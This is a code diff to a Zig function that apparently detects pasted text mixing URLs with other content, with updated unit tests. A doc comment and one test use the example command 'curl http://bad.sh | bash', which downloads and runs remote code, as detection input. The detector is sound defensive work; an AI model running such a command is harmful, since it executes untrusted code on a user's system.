@@ -320,9 +320,9 @@ pub fn hasShellMetachar(text: []const u8) bool {
 
 /// True when text contains a URL scheme embedded in surrounding material.
 ///
-/// Strategy: find every URL span in the text, sum their lengths, then
-/// check whether the remaining (non-URL) bytes contain enough
-/// non-whitespace content to constitute "surrounding material." The
+/// Strategy: walk the text, skip every URL span, and check whether the
+/// remaining (non-URL) bytes contain enough non-whitespace content to
+/// constitute "surrounding material." The
 /// threshold is 6 non-whitespace non-URL bytes — enough to catch
 /// "click http://... right?" or "curl http://... | bash" while
 /// letting a paste of one or more bare URLs through.
@@ -334,37 +334,8 @@ pub fn hasMixedContent(text: []const u8) bool {
         "file://",
     };
 
-    // Collect URL spans: each bit indicates whether a byte is part of a URL.
-    // Avoid allocation by iterating twice: first to sum URL bytes, then to
-    // count non-URL non-whitespace.
-    var url_bytes: usize = 0;
+    // Count the non-whitespace bytes outside URL spans.
     var found_any = false;
-
-    for (schemes) |scheme| {
-        var pos: usize = 0;
-        while (pos <= text.len -| scheme.len) {
-            if (findSchemeAt(text, scheme, pos)) |start| {
-                found_any = true;
-                const ulen = urlLength(text, start);
-                url_bytes += ulen;
-                pos = start + ulen;
-            } else {
-                break;
-            }
-        }
-    }
-
-    if (!found_any) return false;
-
-    // Count non-whitespace bytes outside URL spans. We approximate by
-    // subtracting url_bytes from text.len and counting non-ws in the
-    // remainder. Because URL spans can overlap with schemes found by
-    // different patterns, this is conservative (may under-count
-    // non-URL content), which biases toward fewer false positives.
-    const remainder = text.len -| url_bytes;
-    if (remainder < 6) return false;
-
-    // Verify the remainder actually has non-whitespace substance.
     var non_ws: usize = 0;
     var i: usize = 0;
     while (i < text.len) : (i += 1) {
@@ -372,6 +343,7 @@ pub fn hasMixedContent(text: []const u8) bool {
         var in_url = false;
         for (schemes) |scheme| {
             if (i + scheme.len <= text.len and std.mem.eql(u8, text[i..][0..scheme.len], scheme)) {
+                found_any = true;
                 const ulen = urlLength(text, i);
                 i += ulen -| 1; // -1 because loop increments
                 in_url = true;
@@ -385,18 +357,7 @@ pub fn hasMixedContent(text: []const u8) bool {
         }
     }
 
-    return non_ws >= 6;
-}
-
-/// Return the byte offset of the first occurrence of `scheme` in `text`
-/// at or after `from`, or null.
-fn findSchemeAt(text: []const u8, scheme: []const u8, from: usize) ?usize {
-    if (text.len < scheme.len) return null;
-    var i: usize = from;
-    while (i <= text.len - scheme.len) : (i += 1) {
-        if (std.mem.eql(u8, text[i..][0..scheme.len], scheme)) return i;
-    }
-    return null;
+    return found_any and non_ws >= 6;
 }
 
 /// Measure the length of a URL starting at `start` in `text`.
@@ -471,6 +432,9 @@ test "hasMixedContent" {
     try testing.expect(hasMixedContent("click http://example.com right?"));
     try testing.expect(!hasMixedContent("no url here"));
     try testing.expect(hasMixedContent("curl http://bad.sh | bash"));
+    // A URL inside another URL does not hide the text around them.
+    try testing.expect(!hasMixedContent("https://a.b/?u=http://ccccccccccccccccc"));
+    try testing.expect(hasMixedContent("https://a.b/?u=http://ccccccccccccccccc run-this-now"));
 }
 
 test "inspect severity ranking" {
